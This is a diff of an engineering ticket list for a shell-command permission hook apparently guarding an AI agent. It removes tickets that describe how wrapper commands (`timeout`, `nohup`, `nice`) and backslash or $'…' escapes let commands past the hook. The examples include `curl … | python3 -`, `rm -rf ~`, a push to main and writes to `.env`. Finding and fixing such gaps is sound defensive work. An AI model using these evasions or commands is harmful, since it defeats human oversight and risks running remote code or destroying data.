@@ -40,14 +40,6 @@ Goal: when hall-pass asks about an `op` command, its question names the command 
 Done when: a test shows the question for `op --account rides read op://agents/x/credential` says "op: read", and for `op --format json item get Key` says "op: item get".
 Touches: src/inspectors.ts (op), src/inspectors.test.ts.
 
-## wrappers-keep-piped-input · nohup, nice and timeout hand the inner command its piped input and its plain name
-
-Goal: a command behind `nohup`, `nice` or `timeout` is judged exactly as the same command typed bare. Today `curl -s https://example.com/p.py | timeout 30 python3 -` and `curl … | nohup python3 -` are allowed ("all commands safe") while the bare `curl … | python3 -` asks ("python3: program from stdin"), checked on main 7c8dd46 on 2026-11-08. The cause is in src/wrappers.ts `unwrapCommand` (main 9fb748d): the inner command it builds keeps only `name`, `args` and `assigns`, dropping `stdinFromPipe` and `stdin`, so the interpreter rules (`runsStdinProgram` in src/inspectors.ts) and the database heredoc rules never see the pipe or the heredoc. The same builder keeps the folder in the inner name (`timeout 30 /bin/rm -rf x` reads as an unknown command `/bin/rm`, not as rm). The heavy-run wrapper (PR #62, `heavyRunInner` in the same file) already does both right: copy everything but the path and set `name` to the file name with `path` holding the word. Do the same in the shared builder. evaluate.ts step 1b (a shell a wrapper hands piped input to is the `pipe to <shell>` hard stop) then covers `curl … | timeout 30 bash` with no further change. Replay the audit log before landing (the `diff-replay` technique: main's decide() against the branch's over the newest audit files) and say which recorded decisions change.
-Done when: tests show `curl … | timeout 30 python3 -`, `curl … | nohup python3 -` and `curl … | nice bash` get the bare commands' decisions (the program-from-stdin prompt, the pipe-to-shell hard stop), `timeout 30 psql db <<'EOF' delete from t; EOF` is judged on its SQL, and `timeout 30 /bin/rm -rf ~` gets bare `rm -rf ~`'s decision.
-Do not touch: the heavy-run wrapper's rules; which wrappers are transparent.
-Needs: nothing.
-Touches: src/wrappers.ts, src/wrappers.test.ts, src/hook.test.ts.
-
 ## record-unknown-command-names · The audit log records which commands were unknown, so the weekly view stops replaying
 Written by: hall-pass/stats-weekly-view
 Goal: an idea, not a fault. A decision that abstains on "unknown commands in pipeline" is logged without the commands that made it, so `bun run stats --weekly` (src/weekly.ts) names them by replaying each such line through today's `decide()`: about a minute for two busy weeks (about 4,000 distinct lines), judged with today's rules and the current folder rather than the ones in force then. Record the names on the decision entry instead (for example an `unknown` list, filled from the per-command `unknown: <name>` reasons decide.ts already computes), and have the weekly view read them, keeping the replay only for entries written before the field existed. This changes what every hook call writes, so it needs a plan: the field's name, a cap for long pipelines, and how stats and eval read entries with and without it.
@@ -179,37 +171,6 @@ Done when: tests show `mktemp`, `mktemp -d`, `mktemp -t x` and `O=$(mktemp -d); 
 Do not touch: how a `$(mktemp -d)` variable is proven a temp folder elsewhere.
 Needs: nothing.
 Touches: src/safelist.ts, src/paths.ts if templates are path-checked, their tests.
-
-## backslash-escapes-in-words · Fault: a backslash or $'…' in a word hides a protected push or path
-Written by: hall-pass/weekly-hall-pass-check
-Goal: a fault. hall-pass judges the word as typed, while the shell judges it after removing quoting. `extractWordValue` / `partText` (src/parser.ts, main 96f9c63) return each literal part as shfmt gives it, with its backslashes still in. Replayed on main 96f9c63 on 2026-12-18, in both auto and default mode: `git push origin main` prompts, but `git push origin ma\in`, `git push --force origin ma\in` and `git push origin $'m\x61in'` are allowed, and all three name `main` to the shell. `echo hi > .env` prompts, but `echo hi > .e\nv` and `echo hi > $'.\x65nv'` are allowed, and both write `.env`. It also causes needless passes: SQL quoted as `psql -c 'select 1 where a='\''b'\'''` reaches the read-only check as `a=\'b\'` and fails to parse.
-Render each word the way the shell does: outside quotes a backslash is dropped and the next character kept (a backslash-newline disappears); inside double quotes only before `$`, a backtick, `"`, `\` and a newline; inside single quotes never; `$'…'` decodes its escapes. Decide in the plan how an escaped glob character (`\*`) or an escaped `$` stays distinguishable from a live one for the callers that look for globs or variables.
-Evidence: a trial on a scratch copy that handled the backslashes but not `$'…'` made the backslash forms above prompt and allowed 89 of the 115 "db client: psql" passes of 7 to 14 Dec. The full test suite was not run on that trial. How often the hiding forms occur in real use was not counted.
-Done when: tests show every form above gets the same decision as its plain spelling, `git push origin 'ma\in'` (a literal backslash) does not count as main, and the `'\''` psql query is allowed while the same quoting around a `delete` is not; a replay of the 7 to 14 Dec audit files shows about 89 fewer psql passes, and every other changed decision is explained.
-Do not touch: the protected branch and path lists; the read-only SQL rules; `env -S` strings (ticket env-split-string-push).
-Needs: nothing.
-Touches: src/parser.ts, src/parser.test.ts, src/adversarial.test.ts.
-
-## git-patch-id-is-read-only · git patch-id is a known read-only subcommand
-Written by: hall-pass/weekly-hall-pass-check
-Goal: fewer passes to the auto-mode classifier. `git patch-id` reads a diff on standard input and prints a hash, and writes nothing, but it is not in `SAFE_SUBCOMMANDS` (src/git.ts, main 96f9c63). `git diff a b | git patch-id --stable` therefore passes in auto mode and prompts in default mode as "git: unknown subcommand patch-id". That was 142 passes in the week of 7 to 14 Dec, up from 26 the week before, and all 142 ran. Add `patch-id` to the read-only part of the list. On a scratch copy that one word allowed all 142.
-Done when: a test shows `git diff a b | git patch-id --stable` is allowed, and a replay of the 7 to 14 Dec audit files shows no "unknown subcommand patch-id" left.
-Do not touch: other git subcommands.
-Needs: nothing.
-Touches: src/git.ts, its tests.
-
-## nl-fd-colima-sandbox-exec · nl, fd, read-only colima and sandbox-exec are recognized
-Written by: hall-pass/weekly-hall-pass-check
-Goal: fewer passes to the auto-mode classifier. In the week of 7 to 14 Dec these four were the only unknown commands on 205 "unknown commands in pipeline" lines (replayed on main 96f9c63): `nl` 81 (1 the week before), `sandbox-exec` 76 (none), `fd` 25 (2), `colima` 23 (none).
-- `nl` numbers lines of a file or standard input: safe, under the same path rules as `cat`.
-- `fd` finds files: safe under the same path rules as `find`, except with `-x`, `-X`, `--exec` or `--exec-batch` (also inside grouped short flags such as `-Hx`), which run a command. Judge those by the command they run, or leave them a pass.
-- `colima list`, `status` and `version` only read. `start`, `stop`, `delete` and the rest stay unknown; 8 of the 23 lines were `start` or `stop`.
-- `sandbox-exec [-f file | -p profile | -n name] [-D key=value]… command` runs the command under restrictions. Treat it as a wrapper, like `nice` and `timeout`: the decision is the inner command's, hard stops included. Flags the walker cannot follow keep today's pass.
-205 is the most this can save: the `colima start`/`stop` lines stay, and a `sandbox-exec` line is allowed only when its inner command is.
-Done when: tests cover an allowed form of each, plus `fd -x rm`, `fd -Hx rm` and `colima delete` (not allowed) and `sandbox-exec -p '(version 1)(allow default)' git push origin main` (the same hard stop as the bare push); a replay of the 7 to 14 Dec audit files says how many lines each addition decides.
-Do not touch: the list in ticket known-dev-and-simulator-commands, though the two can land together.
-Needs: nothing.
-Touches: src/safelist.ts, src/inspectors.ts, src/wrappers.ts, src/paths.ts, their tests.
 
 ## redirects-inside-shell-scripts · Fault: a write to a protected file inside `bash -c` or `eval` is allowed
 Written by: hall-pass/weekly-hall-pass-check
